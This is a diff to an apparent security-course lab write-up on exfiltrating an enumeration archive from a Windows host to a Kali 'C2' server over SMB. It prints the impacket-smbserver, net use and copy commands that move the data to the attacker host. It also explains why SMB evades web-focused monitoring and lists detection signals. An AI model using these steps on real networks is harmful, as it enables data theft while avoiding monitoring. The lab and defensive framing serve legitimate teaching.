@@ -253,7 +253,9 @@ dir C:\week6
 1. Identify the exfiltration method used.
 * I'm going to do **SMB** SMB file transfer over TCP 445 from the target (Windows) to the C2 (Kali).
 2. Provide a technical justification for this choice, specifically addressing how it evades standard network monitoring compared to HTTP/HTTPS.
+* `SMB` is the standard Windows file-sharing protocol and is embedded on internal networks, so SMB traffic on port 445 blends in with routine file operations. Unlike `HTTP/HTTPS`, it does not pass through web proxies, `TLS inspection`, or URL/content logging, which is where most enterprise monitoring is concentrated. A file moved over `SMB` looks like ordinary internal activity rather than an outbound data transfer to a perimeter or host sensor focused on web traffic.
 3. Detail how an organization could detect this specific exfiltration method (e.g., beaconing patterns, unusual port usage).
+* SMB is expected between workstations and file servers or domain controllers, so SMB sessions to an unexpected or non-infrastructure host are a strong signal. Other detection points include: outbound connections on 445 to an IP that is not a known file server, a large or unusual volume of data leaving over SMB, and new share mappings **(net use)** to unfamiliar hosts.
 4. Include the commands used to decompress the archive on the C2 server and verify file integrity (e.g., ls, cat of a sample file).
 #### SMB file transfer
 * Make the folder first:
@@ -262,14 +264,16 @@ mkdir -p /home/kali/loot
 ```
 * Set up an SMB server pointed at the `/home/kali/` folder to catch the file:
 ```
-impacket-smbserver loot /home/kali/loot -smb2support -user champuser -password champpass
+sudo impacket-smbserver loot /home/kali/loot -smb2support -user champU -password champP
 ```
 
 * Output Screenshot:
+<img width="1038" height="645" alt="image" src="https://github.com/user-attachments/assets/d429289f-1ba7-4340-a66e-51995fd7afc8" />
+
 
 * On the Windows host via RDP, map the share and copy the archive over:
 ```
-net use \\10.0.17.25\loot /user:champuser champpass
+net use \\10.0.17.25\loot /user:champU champP
 ```
 
 ```
@@ -277,6 +281,8 @@ copy C:\week6\enum_w6.7z \\10.0.17.25\loot\
 ```
 
 * Output Screenshot:
+<img width="1054" height="584" alt="image" src="https://github.com/user-attachments/assets/851b54c9-c5fd-4275-a2a8-4ce77eefbeb2" />
+
 
 #### **Verification on C2**
 * Back on Kali, decompress and verify:
@@ -294,5 +300,8 @@ ls -l
 head -20 01_user_groups_privs.txt
 ```
 
-* Output Screenshot:
-* Screenshot the files listed after extraction and show the output of one file.
+* Screenshot the files listed after extraction and show the output of one file:
+<img width="1070" height="610" alt="image" src="https://github.com/user-attachments/assets/83245922-8882-4b98-a674-4937227fae5c" />
+
+<img width="1412" height="941" alt="image" src="https://github.com/user-attachments/assets/b76351a8-9bd9-4b67-ae63-f24b4e3db4f9" />
+
